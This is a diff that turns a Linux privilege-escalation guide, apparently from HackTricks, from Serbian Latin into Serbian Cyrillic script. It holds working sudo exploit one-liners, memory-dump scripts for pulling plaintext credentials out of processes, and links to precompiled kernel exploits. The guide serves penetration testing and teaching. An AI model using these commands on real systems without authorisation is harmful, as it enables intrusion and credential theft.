@@ -1,14 +1,14 @@
-# Linux Privilege Escalation
+# <span class="translation-source-anchor" id="linux-privilege-escalation"></span>Ескалација привилегија у Линуксу
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-Za širi kontekst i istorijske postupke enumeracije pogledajte resurse g0tmi1k, Payatu, SANS, LPE Workshop, Linux-Privilege-Escalation i linux-private navedene u referencama.<sup>[[5]](#references)[[6]](#references)[[7]](#references)[[10]](#references)[[11]](#references)[[13]](#references)</sup>
+За шири контекст и историјске токове рада за прикупљање информација, упоредите ресурсе g0tmi1k, Payatu, SANS, LPE Workshop, Linux-Privilege-Escalation и linux-private-i наведене у референцама.<sup>[[5]](#references)[[6]](#references)[[7]](#references)[[10]](#references)[[11]](#references)[[13]](#references)</sup>
 
-## Informacije o sistemu
+## <span class="translation-source-anchor" id="system-information"></span>Информације о систему
 
-### Informacije o OS-u
+### <span class="translation-source-anchor" id="os-info"></span>Информације о оперативном систему
 
-Počnimo sa prikupljanjem informacija o OS-u koji je pokrenut.
+Почнимо са прикупљањем информација о оперативном систему који је покренут
 
 ```bash
 (cat /proc/version || uname -a ) 2>/dev/null
@@ -16,27 +16,27 @@ lsb_release -a 2>/dev/null # old, not by default on many systems
 cat /etc/os-release 2>/dev/null # universal on modern systems
 ```
 
-### Putanja
+### Путања
 
-Ako imate **dozvole za pisanje u bilo kojoj fascikli unutar promenljive `PATH`**, možda možete da preuzmete kontrolu nad nekim bibliotekama ili binarnim datotekama:
+Ако **имате дозволу за писање у било коју фасциклу унутар променљиве `PATH`** , можда ћете моћи да отмете неке библиотеке или бинарне датотеке:
 
 ```bash
 echo $PATH
 ```
 
-### Informacije o okruženju
+### <span class="translation-source-anchor" id="env-info"></span>Информације о окружењу
 
-Zanimljive informacije, lozinke ili API ključevi u promenljivama okruženja?
+Има ли занимљивих информација, лозинки или API кључева у променљивама окружења?
 
 ```bash
 (env || set) 2>/dev/null
 ```
 
-### Kernel exploits
+### <span class="translation-source-anchor" id="kernel-exploits"></span>Експлоити за кернел
 
-Proverite verziju kernela i da li postoji exploit koji može da se iskoristi za eskalaciju privilegija.
+Проверите верзију кернела и да ли постоји експлоит који се може искористити за ескалацију привилегија
 
-U [odeljku Kernel/LPE/CVE](../../main-system-information/kernel-lpe-cves/README.md) nalaze se slučajevi lokalne eskalacije i linkovi ka detaljnijim tekstovima o Linux kernelu u oblasti Binary Exploitation. Pre testiranja slučaja proverite da li su build i konfiguracija podložni napadu.
+Одељак [Kernel/LPE/CVE](../../main-system-information/kernel-lpe-cves/README.md) садржи случајеве локалне ескалације и везе ка детаљнијим текстовима о Линукс кернелу у одељку Binary Exploitation. Пре тестирања студије случаја проверите да ли су верзија и конфигурација рањиве.
 
 ```bash
 cat /proc/version
@@ -44,24 +44,24 @@ uname -a
 searchsploit "Linux Kernel"
 ```
 
-Možete pronaći dobar spisak ranjivih kernel verzija i neke već **kompajlirane exploit-e** ovde: [https://github.com/lucyoa/kernel-exploits](https://github.com/lucyoa/kernel-exploits) i [exploitdb sploits](https://gitlab.com/exploit-database/exploitdb-bin-sploits).<sup>[[12]](#references)</sup>\
-Ostali sajtovi na kojima možete pronaći **kompajlirane exploit-e**: [https://github.com/bwbwbwbw/linux-exploit-binaries](https://github.com/bwbwbw/linux-exploit-binaries), [https://github.com/Kabot/Unix-Privilege-Escalation-Exploits-Pack](https://github.com/Kabot/Unix-Privilege-Escalation-Exploits-Pack)
+Добру листу рањивих кернела и неке већ **компајлиране експлоите** можете пронаћи овде: [https://github.com/lucyoa/kernel-exploits](https://github.com/lucyoa/kernel-exploits) и [експлоити са exploitdb](https://gitlab.com/exploit-database/exploitdb-bin-sploits).<sup>[[12]](#references)</sup>\
+Друге веб-локације на којима можете пронаћи **компајлиране експлоите**: [https://github.com/bwbwbwbw/linux-exploit-binaries](https://github.com/bwbwbwbw/linux-exploit-binaries), [https://github.com/Kabot/Unix-Privilege-Escalation-Exploits-Pack](https://github.com/Kabot/Unix-Privilege-Escalation-Exploits-Pack)
 
-Da biste izdvojili sve ranjive verzije kernela sa tog sajta, možete uraditi sledeće:
+Да бисте са те веб-локације издвојили све рањиве верзије кернела, можете да урадите следеће:
 
 ```bash
 curl https://raw.githubusercontent.com/lucyoa/kernel-exploits/master/README.md 2>/dev/null | grep "Kernels: " | cut -d ":" -f 2 | cut -d "<" -f 1 | tr -d "," | tr ' ' '\n' | grep -v "^\d\.\d$" | sort -u -r | tr '\n' ' '
 ```
 
-Alati koji mogu pomoći u pretrazi kernel exploit-a su:
+Алати који могу помоћи у тражењу експлоита за кернел су:
 
 [linux-exploit-suggester.sh](https://github.com/mzet-/linux-exploit-suggester)\
 [linux-exploit-suggester2.pl](https://github.com/jondonas/linux-exploit-suggester-2)\
-[linuxprivchecker.py](http://www.securitysift.com/download/linuxprivchecker.py) (pokrenite NA žrtvi, proverava samo exploit-e za kernel 2.x)
+[linuxprivchecker.py](http://www.securitysift.com/download/linuxprivchecker.py) (покреће се НА жртви, проверава експлоите само за кернел 2.x)
 
-Uvek **pretražite verziju kernela na Google-u**. Možda je verzija vašeg kernela navedena u nekom kernel exploit-u, pa ćete biti sigurni da je taj exploit validan.
+Увек **претражите верзију кернела на Google-у**; можда је ваша верзија кернела наведена у неком експлоиту, па ћете бити сигурни да је тај експлоит важећи.
 
-Dodatne tehnike za iskorišćavanje kernela:
+Додатне технике експлоатације кернела:
 
 {{#ref}}
 ../../../binary-exploitation/linux-kernel-exploitation/adreno-a7xx-sds-rb-priv-bypass-gpu-smmu-kernel-rw.md
@@ -72,7 +72,7 @@ Dodatne tehnike za iskorišćavanje kernela:
 
 ### CVE-2016-5195 (DirtyCow)
 
-Eskalacija privilegija u Linux-u - Linux kernel <= 3.19.0-73.8
+Ескалација привилегија у Линуксу — Линукс кернел <= 3.19.0-73.8
 
 ```bash
 # make dirtycow stable
@@ -82,15 +82,15 @@ https://github.com/dirtycow/dirtycow.github.io/wiki/PoCs
 https://github.com/evait-security/ClickNRoot/blob/master/1/exploit.c
 ```
 
-### Sudo verzija
+### <span class="translation-source-anchor" id="sudo-version"></span>Верзија sudo-а
 
-Na osnovu ranjivih verzija sudo-a koje se pojavljuju u:
+На основу рањивих верзија sudo-а које се појављују у:
 
 ```bash
 searchsploit sudo
 ```
 
-Možete proveriti da li je verzija sudo-a ranjiva pomoću ove grep komande.
+Овом командом grep можете проверити да ли је верзија sudo-а рањива.
 
 ```bash
 sudo -V | grep "Sudo ver" | grep "1\.[01234567]\.[0-9]\+\|1\.8\.1[0-9]\*\|1\.8\.2[01234567]"
@@ -98,21 +98,21 @@ sudo -V | grep "Sudo ver" | grep "1\.[01234567]\.[0-9]\+\|1\.8\.1[0-9]\*\|1\.8\.
 
 ### Sudo < 1.9.17p1
 
-Upstream sudo **1.9.14 through 1.9.17** omogućava neprivilegovanim lokalnim korisnicima da eskaliraju privilegije do root-a putem opcije `--chroot` kada sudo učitava `/etc/nsswitch.conf` iz direktorijuma kojim upravlja korisnik; upstream je ovo ispravio u verziji **1.9.17p1**. Proverite svaku root-setuid sudo binarnu datoteku u relevantnim putanjama, jer `sudo -V` prikazuje samo binarnu datoteku izabranu preko `PATH`. Distribucioni paketi mogu da prenesu ispravku bez promene upstream oznake verzije, zato proverite i status paketa dobavljača. Pogledajte [savetodavno obaveštenje sudo održavaoca](https://www.openwall.com/lists/oss-security/2025/06/30/3).<sup>[[28]](#references)[[29]](#references)</sup>
+Узводне верзије sudo-а **од 1.9.14 до 1.9.17** омогућавају непривилегованим локалним корисницима да добију root привилегије помоћу опције `--chroot` када sudo учитава `/etc/nsswitch.conf` из директоријума под контролом корисника; овај проблем је исправљен у узводној верзији **1.9.17p1**. Проверите све извршне sudo бинарне датотеке са root-setuid дозволама на релевантним путањама, јер `sudo -V` приказује само бинарну датотеку коју бира `PATH`. Пакети дистрибуције можда садрже исправку пренету уназад, а да се ниска верзије узводног пројекта није променила, па проверите и статус пакета код добављача. Погледајте [обавештење одржаваоца sudo-а](https://www.openwall.com/lists/oss-security/2025/06/30/3).<sup>[[28]](#references)[[29]](#references)</sup>
 
-Evo [PoC-a](https://github.com/pr0v3rbs/CVE-2025-32463_chwoot) za iskorišćavanje te [ranjivosti](https://nvd.nist.gov/vuln/detail/CVE-2025-32463). Pre pokretanja exploita proverite da li je vaša verzija `sudo` ranjiva i da li podržava funkciju `chroot`.  
+Ево [PoC-а](https://github.com/pr0v3rbs/CVE-2025-32463_chwoot) за искоришћавање те [рањивости](https://nvd.nist.gov/vuln/detail/CVE-2025-32463). Пре покретања експлоита, уверите се да је ваша верзија `sudo`-а рањива и да подржава функцију `chroot`.  
 
-Za više informacija pogledajte originalno [savetodavno obaveštenje o ranjivosti](https://www.stratascale.com/resource/cve-2025-32463-sudo-chroot-elevation-of-privilege/).<sup>[[28]](#references)</sup>
+Више информација потражите у оригиналном [обавештењу о рањивости](https://www.stratascale.com/resource/cve-2025-32463-sudo-chroot-elevation-of-privilege/).<sup>[[28]](#references)</sup>
 
-### Sudo zaobilaženje pravila zasnovanih na hostu (CVE-2025-32462)
+### <span class="translation-source-anchor" id="sudo-host-based-rules-bypass-cve-2025-32462"></span>Заобилажење правила sudo-а заснованих на имену хоста (CVE-2025-32462)
 
-Upstream sudo **1.8.8 through 1.9.17** može da procenjuje sudoers pravila zasnovana na hostu koristeći **ime hosta koje je zadao korisnik** preko `sudo -h <host>`, umesto **stvarnog imena hosta**; upstream je ovo ispravio u verziji **1.9.17p1**. Korisnik i dalje mora da ima odgovarajući sudoers unos za izabrani host. Proverite i ispravke dobavljača i alternativne sudo binarne datoteke, kao i lokalnu politiku. Pogledajte [savetodavno obaveštenje sudo održavaoca](https://www.openwall.com/lists/oss-security/2025/06/30/2).<sup>[[29]](#references)</sup>
+Узводне верзије sudo-а **од 1.8.8 до 1.9.17** могу да процењују sudoers правила заснована на имену хоста користећи **име хоста које је навео корисник** из `sudo -h <host>` уместо **стварног имена хоста**; овај проблем је исправљен у узводној верзији **1.9.17p1**. Корисник и даље мора да има одговарајући унос у sudoers-у на изабраном хосту. Проверите исправке које су добављачи пренели уназад и алтернативне sudo бинарне датотеке, као и локалну политику. Погледајте [обавештење одржаваоца sudo-а](https://www.openwall.com/lists/oss-security/2025/06/30/2).<sup>[[29]](#references)</sup>
 
-Zahtevi:
-- Ranjiva verzija sudo
-- Sudoers pravila specifična za host (host nije ni trenutno ime hosta ni `ALL`)
+Requirements:
+- Рањива верзија sudo-а
+- Правила sudoers-а специфична за хост (хост није ни тренутно име хоста ни `ALL`)
 
-Primer sudoers obrasca:
+Пример sudoers обрасца:
 
 ```
 Host_Alias     SERVERS = devbox, prodbox
@@ -120,32 +120,32 @@ Host_Alias     PROD    = prodbox
 alice          SERVERS, !PROD = NOPASSWD:ALL
 ```
 
-Iskorišćavanje lažiranjem dozvoljenog hosta:
+Искоришћавање лажирањем дозвољеног хоста:
 
 ```bash
 sudo -h devbox id
 sudo -h devbox -i
 ```
 
-Ako razrešavanje izabranog imena ne uspe, proverite kako se to ime razrešava na hostu. To što se ime pojavljuje u logu ili konfiguracionoj datoteci ne znači da može da se razreši, a za izmenu datoteke `/etc/hosts` obično su potrebna privilegovana prava upisa.
+Ако разрешавање изабраног имена блокира, проверите како се то име разрешава на хосту. Само то што се име појављује у евиденцији или конфигурационој датотеци не значи да може да се разреши, а за измену датотеке `/etc/hosts` обично је потребан привилегован приступ за писање.
 
 #### sudo < v1.8.28
 
-Ovaj [upstream Runas UID bypass](https://ubuntu.com/security/CVE-2019-14287) zahteva efektivno sudo pravilo koje dozvoljava izvršavanje komande kao bilo koji korisnik osim root-a, kao što je `(ALL, !root) /bin/bash`. Pozivalac takođe mora da ima dozvolu da koristi to pravilo, uključujući sve zahteve za autentifikaciju. Proverite bezbednosno obaveštenje za instalirani paket: dobavljači su backportovali ispravku u izdanja čija je prikazana upstream verzija i dalje niža od 1.8.28. Samo pravilo `!root` ili stara verzija ne potvrđuju ranjivost. Tokom pasivnog prikupljanja podataka nemojte testirati privilegovanu komandu.
+Ово [заобилажење Runas UID-а у узводној верзији](https://ubuntu.com/security/CVE-2019-14287) захтева делотворно sudo правило које дозвољава извршавање команде као `ALL` корисници, осим root-а, на пример `(ALL, !root) /bin/bash`. Позивалац такође мора да има дозволу да користи то правило, укључујући и све захтеве за аутентификацију. Проверите обавештење о пакету који је инсталиран: добављачи су пренели исправку у издања чија је приказана узводна верзија и даље старија од 1.8.28. Правило `!root` или стара верзија сами по себи не потврђују изложеност. Не тестирајте привилеговану команду током пасивног прикупљања информација.
 
 ```
 sudo -u#-1 /bin/bash
 ```
 
-### Dmesg provera potpisa nije uspela
+### <span class="translation-source-anchor" id="dmesg-signature-verification-failed"></span>Провера потписа Dmesg-а није успела
 
-Pogledajte **HTB box smasher2** za **primer** kako bi ova ranjivost mogla da se iskoristi.
+Погледајте **smasher2 кутију са HTB-а** за **пример** како би ова рањивост могла да се искористи
 
 ```bash
 dmesg 2>/dev/null | grep "signature"
 ```
 
-### Još enumeracije sistema
+### <span class="translation-source-anchor" id="more-system-enumeration"></span>Додатно набрајање системских информација
 
 ```bash
 date 2>/dev/null #Date
@@ -154,7 +154,7 @@ lscpu #CPU info
 lpstat -a 2>/dev/null #Printers info
 ```
 
-## Nabrojte moguće odbrane
+## <span class="translation-source-anchor" id="enumerate-possible-defenses"></span>Набројте могуће механизме заштите
 
 ### AppArmor
 
@@ -188,7 +188,7 @@ fi
 (grep "exec-shield" /etc/sysctl.conf || echo "Not found Execshield")
 ```
 
-### SElinux
+### SELinux
 
 ```bash
  (sestatus 2>/dev/null || echo "Not found sestatus")
@@ -201,18 +201,18 @@ cat /proc/sys/kernel/randomize_va_space 2>/dev/null
 #If 0, not enabled
 ```
 
-## Izlazak iz kontejnera
+## <span class="translation-source-anchor" id="container-breakout"></span>Излазак из контејнера
 
-Ako ste unutar kontejnera, počnite od sledećeg odeljka o bezbednosti kontejnera, a zatim pređite na stranice o zloupotrebama specifičnim za runtime:
+Ако се налазите унутар контејнера, почните са следећим одељком о безбедности контејнера, а затим пређите на странице о злоупотребама специфичним за окружење за извршавање:
 
 
 {{#ref}}
 ../../containers-namespaces/container-security/
 {{#endref}}
 
-## Diskovi
+## <span class="translation-source-anchor" id="drives"></span>Disk jedinice
 
-Proverite **šta je montirano i demontirano**, gde i zašto. Ako je nešto demontirano, možete pokušati da ga montirate i potražite privatne informacije.
+Проверите **шта је монтирано, а шта демонтирано**, где и зашто. Ако нешто није монтирано, можете покушати да га монтирате и проверите да ли садржи приватне податке
 
 ```bash
 ls /dev 2>/dev/null | grep -i "sd"
@@ -221,37 +221,37 @@ cat /etc/fstab 2>/dev/null | grep -v "^#" | grep -Pv "\W*\#" 2>/dev/null
 grep -E "(user|username|login|pass|password|pw|credentials)[=:]" /etc/fstab /etc/mtab 2>/dev/null
 ```
 
-## Korisni alati
+## <span class="translation-source-anchor" id="useful-software"></span>Корисни софтвер
 
-Izlistajte korisne binarne fajlove
+Набројте корисне бинарне датотеке
 
 ```bash
 which nmap aws nc ncat netcat nc.traditional wget curl ping gcc g++ make gdb base64 socat python python2 python3 python2.7 python2.6 python3.6 python3.7 perl php ruby xterm doas sudo fetch docker lxc ctr runc rkt kubectl 2>/dev/null
 ```
 
-Takođe, proverite da li je **instaliran neki kompajler**. Ovo je korisno ako treba da upotrebite neki kernel exploit, jer se preporučuje da ga kompajlirate na mašini na kojoj ćete ga koristiti (ili na sličnoj mašini).
+Такође проверите да ли је **инсталиран неки компајлер**. То је корисно ако треба да употребите неки експлоит за језгро, јер се препоручује да га компајлирате на машини на којој ћете га користити (или на некој сличној)
 
 ```bash
 (dpkg --list 2>/dev/null | grep "compiler" | grep -v "decompiler\|lib" 2>/dev/null || yum list installed 'gcc*' 2>/dev/null | grep gcc 2>/dev/null; which gcc g++ 2>/dev/null || locate -r "/gcc[0-9\.-]\+$" 2>/dev/null | grep -v "/doc/")
 ```
 
-### Instaliran ranjiv softver
+### <span class="translation-source-anchor" id="vulnerable-software-installed"></span>Инсталиран рањив софтвер
 
-Proverite **verzije instaliranih paketa i servisa**. Možda postoji neka stara verzija Nagiosa (na primer) koja se može iskoristiti za eskalaciju privilegija…\
-Preporučuje se da ručno proverite verzije sumnjivijeg instaliranog softvera.
+Проверите **верзије инсталираних пакета и сервиса**. Можда постоји нека стара верзија Nagios-а (на пример) која би могла да се искористи за ескалацију привилегија…\
+Препоручује се да ручно проверите верзије сумњивијег инсталираног софтвера.
 
 ```bash
 dpkg -l #Debian
 rpm -qa #Centos
 ```
 
-Ako imate SSH pristup mašini, možete da koristite i **openVAS** da proverite da li su na njoj instalirani zastareli i ranjivi softveri.
+Ако имате SSH приступ машини, можете користити и **OpenVAS** да проверите да ли је на њој инсталиран застарео и рањив софтвер.
 
-> [!NOTE] > _Imajte na umu da će ove komande prikazati mnogo informacija koje će uglavnom biti beskorisne, zato se preporučuje korišćenje aplikacija kao što je OpenVAS ili sličnih, koje će proveriti da li je neka instalirana verzija softvera ranjiva na poznate exploite_
+> [!NOTE] > _Имајте у виду да ће ове команде приказати много информација које углавном нису корисне. Зато се препоручује употреба апликација као што је OpenVAS или сличних алата, који ће проверити да ли је нека инсталирана верзија софтвера рањива на познате експлоите_
 
-## Procesi
+## <span class="translation-source-anchor" id="processes"></span>Процеси
 
-Pogledajte **koji procesi** se izvršavaju i proverite da li neki proces ima **veće privilegije nego što bi trebalo** (možda se tomcat izvršava kao root?)
+Погледајте **који се процеси** извршавају и проверите да ли неки од њих има **веће привилегије него што би требало** (можда се tomcat извршава као root?)
 
 ```bash
 ps aux
@@ -259,27 +259,27 @@ ps -ef
 top -n 1
 ```
 
-Uvek proverite da li su pokrenuti [**electron/cef/chromium debuggers**](../../software-information/electron-cef-chromium-debugger-abuse.md); možete ih zloupotrebiti za eskalaciju privilegija. **Linpeas** ih otkriva proverom parametra `--inspect` u komandnoj liniji procesa.\
-Takođe **proverite svoja ovlašćenja nad binarnim datotekama procesa**; možda možete da prepišete nečiju datoteku.
+Увек проверите да ли су покренути неки [**electron/cef/chromium дебагери** ; могли бисте да их злоупотребите за ескалацију привилегија](../../software-information/electron-cef-chromium-debugger-abuse.md). **Linpeas** их открива провером параметра `--inspect` у командној линији процеса.\
+Такође **проверите своја овлашћења над извршним датотекама процеса**; можда можете да препишете нечију датотеку.
 
-### Lanci roditeljskih i podređenih procesa između različitih korisnika
+### <span class="translation-source-anchor" id="cross-user-parent-child-chains"></span>Ланци родитељских и дечјих процеса између корисника
 
-Podređeni proces koji se izvršava pod **drugim korisnikom** od svog roditeljskog procesa nije automatski zlonameran, ali predstavlja koristan **triage signal**. Neki prelazi su očekivani (`root` pokreće servisnog korisnika, upravljači prijavom kreiraju procese sesije), ali neuobičajeni lanci mogu otkriti omotače, pomoćne alate za debagovanje, perzistenciju ili slabe granice poverenja u runtime-u.
+Дечји процес који се покреће под **другим корисником** од свог родитељског процеса није аутоматски злонамеран, али представља користан **сигнал за тријажу**. Неки прелази су очекивани (`root` покреће сервисног корисника, менаџери пријављивања креирају процесе сесије), али необични ланци могу открити омотаче, помоћне алате за отклањање грешака, механизме постојаности или слабе границе поверења у окружењу извршавања.
 
-Brza provera:
+Брзи преглед:
 
 ```bash
 ps -eo pid,ppid,user,comm,args --sort=ppid
 pstree -alp
 ```
 
-Ako pronađeš neočekivan lanac, proveri komandnu liniju roditeljskog procesa i sve datoteke koje utiču na njegovo ponašanje (`config`, `EnvironmentFile`, pomoćne skripte, radni direktorijum, argumente u koje može da se upisuje). U nekoliko stvarnih privesc slučajeva, sam child proces nije mogao da se menja, ali mogao je config kojim upravlja parent proces ili lanac pomoćnih skripti.
+Ако наиђете на неочекивани ланац, прегледајте командну линију родитељског процеса и све датотеке које утичу на његово понашање (`config`, `EnvironmentFile`, помоћне скрипте, радни директоријум, уписиве аргументе). У неколико стварних случајева ескалације привилегија није било могуће уписивати у сам дечји процес, али је то било могуће у **конфигурацију под контролом родитељског процеса** или у ланац помоћних алата.
 
-### Izbrisani executables i otvorene datoteke koje su izbrisane
+### <span class="translation-source-anchor" id="deleted-executables-and-deleted-open-files"></span>Обрисане извршне датотеке и датотеке отворене пре брисања
 
-Runtime artifacts su često i dalje dostupni **nakon brisanja**. Ovo je korisno i za eskalaciju privilegija i za pribavljanje dokaza iz procesa koji već ima otvorene osetljive datoteke.
+Артефактима извршавања често се може приступити и **након брисања**. То је корисно и за ескалацију привилегија и за враћање доказа из процеса у коме су већ отворене осетљиве датотеке.
 
-Proveri da li postoje izbrisani executables:
+Потражите обрисане извршне датотеке:
 
 ```bash
 pid=<PID>
@@ -288,56 +288,56 @@ readlink /proc/$pid/exe
 tr '\0' ' ' </proc/$pid/cmdline; echo
 ```
 
-Ako `/proc/<PID>/exe` pokazuje na `(deleted)`, proces i dalje pokreće staru binarnu sliku iz memorije. To je snažan signal za dalje istraživanje, jer:
+Ако `/proc/<PID>/exe` упућује на `(deleted)`, процес и даље покреће стару слику бинарне датотеке из меморије. То је снажан сигнал да треба истражити, јер:
 
-- uklonjiva izvršna datoteka može sadržati zanimljive stringove ili akreditive
-- pokrenuti proces možda i dalje izlaže korisne deskriptore datoteka
-- obrisana privilegovana binarna datoteka može ukazivati na nedavno neovlašćeno menjanje ili pokušaj uklanjanja tragova
+- уклоњена извршна датотека можда садржи занимљиве ниске или акредитиве
+- покренути процес можда и даље излаже корисне описнике датотека
+- обрисана привилегована бинарна датотека може указивати на недавно неовлашћено мењање или покушај уклањања трагова
 
-Prikupite globalno obrisane otvorene datoteke:
+Прикупите глобално датотеке отворене пре брисања:
 
 ```bash
 lsof +L1
 ```
 
-Ako pronađeš zanimljiv deskriptor, preuzmi ga direktno:
+Ако пронађете занимљив описник, опоравите датотеку директно:
 
 ```bash
 ls -l /proc/<PID>/fd
 cat /proc/<PID>/fd/<FD>
 ```
 
-Ovo je posebno korisno kada proces i dalje ima otvorenu obrisanu tajnu, skriptu, izvoz baze podataka ili flag datoteku.
+Ово је нарочито корисно када процес и даље има отворену обрисану тајну, скрипту, извоз базе података или датотеку са заставицом.
 
-### Nadzor procesa
+### <span class="translation-source-anchor" id="process-monitoring"></span>Надгледање процеса
 
-Za nadzor procesa možete koristiti alate kao što je [**pspy**](https://github.com/DominicBreuker/pspy). Ovo može biti veoma korisno za prepoznavanje ranjivih procesa koji se često pokreću ili se pokreću kada se ispuni određeni skup uslova.
+За надгледање процеса можете користити алате као што је [**pspy**](https://github.com/DominicBreuker/pspy). Ово може бити веома корисно за откривање рањивих процеса који се често извршавају или покрећу када се испуни одређени скуп услова.
 
-#### Linux ProcMon uz sudo
+#### <span class="translation-source-anchor" id="linux-procmon-under-sudo"></span>ProcMon за Linux под sudo-ом
 
-[ProcMon for Linux](https://github.com/microsoft/ProcMon-for-Linux) može da prati izabrane procese i sistemske pozive i da sačuva SQLite trag. Ako `sudo -l` dozvoljava neograničeno pokretanje komande `procmon` sa root privilegijama, razmotrite da li bi ona mogla da nadzire ulaz ili izlaz procesa drugog korisnika. Ova dozvola je samo smernica za proveru: važni su podrška za tracer, efektivna politika i aktivnost odgovarajućeg procesa. Datoteke sa tragovima mogu da sadrže tajne, zato pažljivo pregledajte ovlašćene izvoze i izbegavajte prikupljanje podataka o nepovezanim procesima.
+[ProcMon за Linux](https://github.com/microsoft/ProcMon-for-Linux) може да прати изабране процесе и системске позиве и да сачува SQLite траг. Ако `sudo -l` дозвољава неограничено покретање команде `procmon` са могућношћу рада као root, размислите да ли би она могла да прати улаз или излаз процеса другог корисника. Ова дозвола је само смерница за даљу проверу: важни су подршка за праћење, ефективна политика и активност одговарајућег процеса. Датотеке трагова могу да садрже тајне, зато пажљиво прегледајте одобрене извозе и избегавајте прикупљање података о неповезаним процесима.
 
-### Memorija procesa
+### <span class="translation-source-anchor" id="process-memory"></span>Меморија процеса
 
-Neke serverske usluge čuvaju **kredencijale u čistom tekstu u memoriji**.\
-Obično će vam biti potrebne **root privilegije** da biste čitali memoriju procesa koji pripadaju drugim korisnicima, pa je ovo uglavnom korisnije kada već imate root pristup i želite da pronađete dodatne kredencijale.\
-Međutim, imajte na umu da **kao običan korisnik možete čitati memoriju procesa koji su u vašem vlasništvu**.
+Неке услуге на серверу чувају **акредитиве у чистом тексту у меморији**.\
+Обично су вам потребне **root привилегије** да бисте читали меморију процеса који припадају другим корисницима, па је ово обично корисније када већ имате root привилегије и желите да откријете још акредитива.\
+Међутим, имајте на уму да **као обичан корисник можете читати меморију процеса који су у вашем власништву**.
 
 > [!WARNING]
-> Imajte na umu da danas većina računara **podrazumevano ne dozvoljava ptrace**, što znači da ne možete da izbacite memoriju drugih procesa koji pripadaju vašem neprivilegovanom korisniku.
+> Имајте на уму да данас већина машина **подразумевано не дозвољава ptrace** , што значи да не можете да исписујете садржај других процеса који припадају вашем кориснику без привилегија.
 >
-> Datoteka _**/proc/sys/kernel/yama/ptrace_scope**_ kontroliše dostupnost ptrace-a:
+> Датотека _**/proc/sys/kernel/yama/ptrace_scope**_ контролише доступност ptrace-а:
 >
-> - **kernel.yama.ptrace_scope = 0**: svi procesi mogu da se debaguju, pod uslovom da imaju isti uid. Ovo je klasičan način na koji je ptrace radio.
-> - **kernel.yama.ptrace_scope = 1**: može da se debaguje samo roditeljski proces.
-> - **kernel.yama.ptrace_scope = 2**: samo administrator može da koristi ptrace, jer je za to potrebna mogućnost CAP_SYS_PTRACE.
-> - **kernel.yama.ptrace_scope = 3**: nijedan proces ne može da se prati pomoću ptrace-a. Kada se ova vrednost postavi, potrebno je ponovo pokrenuti sistem da bi se ptrace ponovo omogućio.
+> - **kernel.yama.ptrace_scope = 0**: могуће је отклањати грешке у свим процесима, све док имају исти uid. Овако је ptrace традиционално функционисао.
+> - **kernel.yama.ptrace_scope = 1**: могуће је отклањати грешке само у процесу-родитељу.
+> - **kernel.yama.ptrace_scope = 2**: ptrace може да користи само администратор, јер је за то потребна могућност CAP_SYS_PTRACE.
+> - **kernel.yama.ptrace_scope = 3**: ниједан процес не може да се прати помоћу ptrace-а. Када се ова вредност постави, потребно је поново покренути систем да би се ptrace поново омогућио.
 
-Proces sa istim UID-om koji nakratko otključa password vault može predstavljati zasebnu granicu zaštite kredencijala. Kada je praćenje dozvoljeno, aktivan proces čiji se sadržaj može izbaciti iz memorije može izložiti lozinku vault-a kroz ulazne sistemske pozive ili memoriju, čak i kada je sama šifrovana datoteka vault-a i dalje zaštićena. `ptrace_scope=0` je samo jedan od preduslova: važni su i podudarni kredencijali, mogućnost izbacivanja sadržaja ciljnog procesa iz memorije, drugi Linux bezbednosni moduli i trajanje procesa. Da bi unos iz vault-a postao Unix root prijava, potrebno je zasebno proveriti ponovnu upotrebu kredencijala. Rutinsko prikupljanje podataka treba da navede politiku i potencijalni proces ili putanje do vault-a, a ne da hvata ulaz ili ispisuje tajne. Pogledajte [Yama dokumentaciju kernela](https://cdn.kernel.org/doc/html/latest/admin-guide/LSM/Yama.html) i [provere ptrace pristupa](https://man7.org/linux/man-pages/man2/ptrace.2.html).
+Процес са истим UID-ом који накратко откључава трезор лозинки може представљати засебну границу акредитива. Када је праћење дозвољено, активан процес чији се садржај може исписати може открити лозинку трезора кроз своје улазне системске позиве или меморију, иако сама шифрована датотека трезора остаје заштићена. `ptrace_scope=0` је само један од предуслова: важни су и подударни акредитиви, могућност исписивања садржаја циљног процеса, други Линукс безбедносни модули и трајање процеса. Да би се утврдило да ли се унос из трезора може поново употребити за пријаву као Unix root, потребно је засебно проверити поновну употребу акредитива. Рутинско пописивање треба да прикаже политику и потенцијалне путање до процеса или трезора, а не да снима улаз или исписује тајне. Погледајте [документацију кернела за Yama](https://cdn.kernel.org/doc/html/latest/admin-guide/LSM/Yama.html) и [провере приступа ptrace-а](https://man7.org/linux/man-pages/man2/ptrace.2.html).
 
 #### GDB
 
-Ako imate pristup memoriji FTP usluge (na primer), možete da preuzmete Heap i u njemu potražite kredencijale.
+Ако имате приступ меморији FTP услуге (на пример), могли бисте да дохватите хип и претражите акредитиве у њему.
 
 ```bash
 gdb -p <FTP_PROCESS_PID>
@@ -348,7 +348,7 @@ gdb -p <FTP_PROCESS_PID>
 strings /tmp/mem_ftp #User and password
 ```
 
-#### GDB skripta
+#### <span class="translation-source-anchor" id="gdb-script"></span>GDB скрипта
 
 ```bash:dump-memory.sh
 #!/bin/bash
@@ -361,9 +361,9 @@ grep rw-p /proc/$1/maps \
 done
 ```
 
-#### /proc/$pid/maps & /proc/$pid/mem
+#### <span class="translation-source-anchor" id="procpidmaps--procpidmem"></span>/proc/$pid/maps и /proc/$pid/mem
 
-Za dati ID procesa, **maps prikazuje kako je memorija mapirana unutar virtuelnog adresnog prostora tog procesa**; prikazuje i **dozvole za svaki mapirani region**. Pseudo-datoteka **mem** **izlaže samu memoriju procesa**. Iz datoteke **maps** saznajemo koji su **memorijski regioni čitljivi** i koji su njihovi pomaci. Ove informacije koristimo da **premotamo datoteku mem do željenih pozicija i izvezemo sve čitljive regione** u datoteku.
+За дати ID процеса, **maps приказује како је меморија мапирана унутар** виртуелног адресног простора тог процеса; такође приказује **дозволе за сваку мапирану област**. Псеудодатотека **mem** **излаже саму меморију процеса**. Из датотеке **maps** сазнајемо које су **меморијске области читљиве** и који су њихови помаци. Ове информације користимо да бисмо **померили позицију у датотеци mem и исписали све читљиве области** у датотеку.
 
 ```bash
 procdump()
@@ -380,16 +380,16 @@ procdump()
 
 #### /dev/mem
 
-`/dev/mem` omogućava pristup **fizičkoj** memoriji sistema, a ne virtuelnoj memoriji. Virtuelnom adresnom prostoru kernela može se pristupiti pomoću /dev/kmem.\
-Obično, `/dev/mem` mogu da čitaju samo **root** i grupa **kmem**.
